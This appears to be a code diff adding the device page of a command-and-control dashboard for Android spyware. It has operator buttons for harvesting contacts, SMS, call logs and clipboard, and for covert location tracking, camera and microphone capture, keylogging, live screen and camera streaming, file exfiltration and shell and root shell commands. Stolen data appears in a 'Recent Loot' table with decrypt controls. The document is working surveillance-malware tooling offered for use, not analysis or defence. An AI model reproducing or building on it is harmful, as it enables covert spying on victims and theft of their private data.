@@ -1,0 +1,173 @@
+{% extends "base.html" %}
+{% block title %}Device {{ device.id }}{% endblock %}
+{% block content %}
+<h1>Device <span class="mono">{{ device.id }}</span></h1>
+
+<div class="grid stats">
+  <div class="card"><div class="card-title">Status</div><div class="card-value" id="dev-status">{{ device.status }}</div></div>
+  <div class="card"><div class="card-title">Last seen</div><div class="card-value" id="dev-last-seen">{{ device.last_seen }}</div></div>
+  <div class="card"><div class="card-title">Protocol</div><div class="card-value">{{ device.protocol_version }}</div></div>
+  <div class="card"><div class="card-title">Beacon</div><div class="card-value" id="dev-beacon">{{ device.beacon_interval }}s</div></div>
+</div>
+
+<div class="panel" id="stream-panel" style="display:none;">
+  <h2>Live <span id="stream-type"></span></h2>
+  <img id="stream-img" style="max-width:100%;border-radius:6px;background:#000;" alt="stream">
+  <div id="stream-audio-status" style="color:#8a8f98;font-size:12px;"></div>
+  <button class="cmd-btn stream-stop" id="stream-stop-btn">Stop Stream</button>
+</div>
+
+<div class="panel">
+  <h2>Commands</h2>
+
+  <div class="cmd-section">
+    <h3>Reconnaissance</h3>
+    <div class="cmd-grid">
+      <button class="cmd-btn" data-cmd="device_info" data-args='{}'>Device Info</button>
+      <button class="cmd-btn" data-cmd="apps" data-args='{}'>Apps</button>
+      <button class="cmd-btn" data-cmd="network" data-args='{}'>Network</button>
+      <button class="cmd-btn" data-cmd="wifi_scan" data-args='{}'>WiFi Scan</button>
+    </div>
+  </div>
+
+  <div class="cmd-section">
+    <h3>Personal Data</h3>
+    <div class="cmd-grid">
+      <button class="cmd-btn" data-cmd="contacts" data-args='{"limit":200}'>Contacts</button>
+      <button class="cmd-btn" data-cmd="sms" data-args='{"limit":50}'>SMS</button>
+      <button class="cmd-btn" data-cmd="calllog" data-args='{"limit":200}'>Call Log</button>
+      <button class="cmd-btn" data-cmd="clipboard" data-args='{}'>Clipboard</button>
+    </div>
+  </div>
+
+  <div class="cmd-section">
+    <h3>Surveillance</h3>
+    <div class="cmd-grid">
+      <button class="cmd-btn" data-cmd="location" data-args='{}'>Location</button>
+      <button class="cmd-btn" data-cmd="camera" data-args='{"lens":"back"}'>Camera</button>
+      <button class="cmd-btn" data-cmd="camera" data-args='{"lens":"front"}'>Camera Front</button>
+      <button class="cmd-btn" data-cmd="mic" data-args='{"seconds":10}'>Mic 10s</button>
+      <button class="cmd-btn" data-cmd="screenshot" data-args='{}'>Screenshot</button>
+      <button class="cmd-btn" data-cmd="keylog" data-args='{"limit":500}'>Keylog</button>
+      <button class="cmd-btn" data-cmd="clipboard_watch" data-args='{"op":"dump"}'>Clipboard Log</button>
+    </div>
+  </div>
+
+  <div class="cmd-section">
+    <h3>Live Streams</h3>
+    <div class="cmd-grid">
+      <button class="cmd-btn stream-btn" data-cmd="screen_stream" data-args='{"op":"start","fps":3}' data-stream="screen">Start Screen</button>
+      <button class="cmd-btn stream-btn" data-cmd="cam_stream" data-args='{"op":"start","lens":"back","fps":5}' data-stream="cam">Start Camera</button>
+      <button class="cmd-btn stream-btn" data-cmd="mic_stream" data-args='{"op":"start"}' data-stream="mic">Start Mic</button>
+    </div>
+  </div>
+
+  <div class="cmd-section">
+    <h3>Files</h3>
+    <div class="cmd-grid">
+      <button class="cmd-btn" data-cmd="file" data-args='{"op":"list","path":"/sdcard"}'>/sdcard</button>
+      <button class="cmd-btn" data-cmd="file" data-args='{"op":"list","path":"/sdcard/Download"}'>Downloads</button>
+      <button class="cmd-btn" data-cmd="file" data-args='{"op":"list","path":"/sdcard/DCIM"}'>DCIM</button>
+      <button class="cmd-btn" data-cmd="file" data-args='{"op":"list","path":"/sdcard/Documents"}'>Documents</button>
+      <button class="cmd-btn" data-cmd="file_exfil" data-args='{"max_mb":100}'>File Scan</button>
+    </div>
+  </div>
+
+  <div class="cmd-section">
+    <h3>Control</h3>
+    <div class="cmd-grid">
+      <button class="cmd-btn" data-cmd="shell" data-args='{"command":"id"}'>Shell: id</button>
+      <button class="cmd-btn" data-cmd="shell" data-args='{"command":"uname -a"}'>Shell: uname</button>
+      <button class="cmd-btn" data-cmd="root_shell" data-args='{"cmd":"id"}'>Root: id</button>
+      <button class="cmd-btn" data-cmd="auto_grant_log" data-args='{}'>Auto-grant Log</button>
+      <button class="cmd-btn" data-cmd="uid2000_helper" data-args='{}'>Shell Context</button>
+    </div>
+  </div>
+
+  <div class="cmd-section">
+    <h3>Custom Command</h3>
+    <textarea id="cmd-custom" rows="2" placeholder='{"cmd":"...","args":{...}}'></textarea>
+    <button id="cmd-send-custom">Send Custom</button>
+  </div>
+
+  <h3 style="margin-top:24px;">Output</h3>
+  <div id="cmd-output"></div>
+</div>
+
+<div class="panel">
+  <h2>Ratchet State</h2>
+  {% if ratchet %}
+    <p>Version: {{ ratchet.version }} | Updated: {{ ratchet.updated_at }}</p>
+    <p class="mono">Last remote DH: {{ ratchet.last_remote_dh_pub }}</p>
+  {% else %}
+    <p class="empty">Ratchet not initialized (v2 session).</p>
+  {% endif %}
+</div>
+
+<div class="panel">
+  <h2>Command History</h2>
+  <div id="device-commands"></div>
+</div>
+
+<div class="panel">
+  <h2>Recent Loot</h2>
+  <table class="tbl">
+    <thead><tr><th>ID</th><th>Type</th><th>Size</th><th>Time</th><th></th></tr></thead>
+    <tbody>
+    {% for l in loot %}
+      <tr>
+        <td><a href="{{ url_for('dashboard.loot_detail', loot_id=l.id) }}">{{ l.id }}</a></td>
+        <td>{{ l.data_type }}</td>
+        <td>{{ l.size_bytes }}</td>
+        <td>{{ l.timestamp }}</td>
+        <td><button class="decrypt-btn" type="button" data-loot="{{ l.id }}">decrypt</button></td>
+      </tr>
+    {% else %}
+      <tr><td colspan="5" class="empty">No loot</td></tr>
+    {% endfor %}
+    </tbody>
+  </table>
+</div>
+
+<script>
+window.__DEVICE_ID__ = "{{ device.id }}";
+</script>
+{% endblock %}
+
+{% block scripts %}
+<script src="{{ url_for('dashboard.static', filename='js/result-renderers.js') }}"></script>
+<script src="{{ url_for('dashboard.static', filename='js/command-buttons.js') }}"></script>
+<script src="{{ url_for('dashboard.static', filename='js/streaming.js') }}"></script>
+<script>
+(function () {
+  document.querySelectorAll('.decrypt-btn').forEach(function (b) {
+    b.addEventListener('click', async function () {
+      var id = b.dataset.loot;
+      var r = await fetch('/ui/api/loot/' + id + '/decrypt', {
+        method: 'POST', credentials: 'include'
+      });
+      var j = await r.json();
+      var poll = setInterval(async function () {
+        var s = await fetch('/ui/api/decrypt/' + j.job_id, { credentials: 'include' });
+        var sj = await s.json();
+        if (sj.status !== 'pending') {
+          clearInterval(poll);
+          var out = document.getElementById('cmd-output');
+          var d = document.createElement('div');
+          d.className = 'output-block';
+          d.innerHTML = '<div class="output-head">loot ' + id + ' decrypted</div>' +
+            '<pre>' + escapeHtml(sj.content || '') + '</pre>';
+          out.insertBefore(d, out.firstChild);
+        }
+      }, 1500);
+    });
+  });
+
+  function escapeHtml(s) {
+    return String(s)
+      .replace(/&/g, '&amp;').replace(/</g, '&lt;')
+      .replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+  }
+})();
+</script>
+{% endblock %}
